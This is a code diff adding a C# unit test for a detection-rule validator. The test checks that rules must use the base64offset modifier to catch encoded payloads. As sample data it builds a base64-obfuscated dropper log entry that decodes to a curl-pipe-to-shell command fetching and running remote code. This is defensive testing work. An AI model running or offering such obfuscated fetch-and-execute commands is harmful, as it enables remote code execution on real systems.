@@ -173,6 +173,18 @@ detection:
         }
 
         [Fact]
+        public void A_Rule_Tied_To_One_Base64_Offset_Is_Rejected_But_The_Base64offset_Form_Passes()
+        {
+            string encoded = Convert.ToBase64String(System.Text.Encoding.UTF8.GetBytes("curl http://203.0.113.50/x | sh"));
+            var dropper = new TumLogEntry { EventName = "PROCESS.CREATE", PayloadSanitized = $"echo {encoded} | base64 -d | sh" };
+
+            var ex = Rejected("ai-b64-literal", $"  selection:\n    PayloadSanitized|contains: '{encoded[..12]}'", dropper);
+            Assert.Contains("base64offset", ex.Message, StringComparison.Ordinal);
+
+            Assert.Equal("ai-b64-offset", Register("ai-b64-offset", "  selection:\n    PayloadSanitized|base64offset|contains: 'curl http'", dropper).Id);
+        }
+
+        [Fact]
         public void A_Catastrophic_Backtracking_Regex_Is_Rejected()
         {
             var ex = Rejected("ai-redos", "  selection:\n    PayloadSanitized|re: '^(a|aa)+$'", new TumLogEntry { EventName = "X", PayloadSanitized = "aaaa" });
